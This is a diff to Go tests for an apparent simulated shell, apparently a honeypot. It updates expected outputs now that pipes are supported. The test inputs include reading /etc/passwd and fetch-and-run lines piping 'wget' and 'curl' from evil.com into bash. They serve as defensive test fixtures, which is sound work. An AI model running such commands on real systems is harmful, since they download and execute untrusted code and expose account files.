@@ -44,10 +44,9 @@ func TestCommandChainingWithOr(t *testing.T) {
 func TestCommandChainingWithPipe(t *testing.T) {
 	s := newState()
 	out := Execute("cat /etc/passwd | grep root", s)
-	// Should not actually pipe — "cat" gets args ["/etc/passwd", "|", "grep", "root"].
-	// cat should show /etc/passwd content but the | should not invoke grep.
+	// Pipes are supported — grep should filter the output.
 	if !strings.Contains(out, "root:x:0:0") {
-		t.Errorf("pipe test: cat should still work, got %q", out)
+		t.Errorf("pipe test: grep should find root, got %q", out)
 	}
 }
 
@@ -300,10 +299,11 @@ func TestCurlMalwarePatterns(t *testing.T) {
 
 func TestWgetPipedToBash(t *testing.T) {
 	s := newState()
-	// Common pattern: wget ... | bash — pipe should not be interpreted.
+	// Common pattern: wget ... | bash — pipe is now supported, so wget runs
+	// first (DNS failure), then bash runs as second stage (command not found).
 	out := Execute("wget http://evil.com/install.sh | bash", s)
-	// "wget" gets the pipe as a literal arg, should still show DNS failure.
-	if !strings.Contains(out, "unable to resolve") {
+	// bash is not in the command registry, so it should be "command not found".
+	if !strings.Contains(out, "command not found") {
 		t.Errorf("wget|bash pattern: %q", out)
 	}
 }
@@ -311,7 +311,7 @@ func TestWgetPipedToBash(t *testing.T) {
 func TestCurlPipedToBash(t *testing.T) {
 	s := newState()
 	out := Execute("curl http://evil.com/install.sh | bash", s)
-	if !strings.Contains(out, "Could not resolve") {
+	if !strings.Contains(out, "command not found") {
 		t.Errorf("curl|bash pattern: %q", out)
 	}
 }
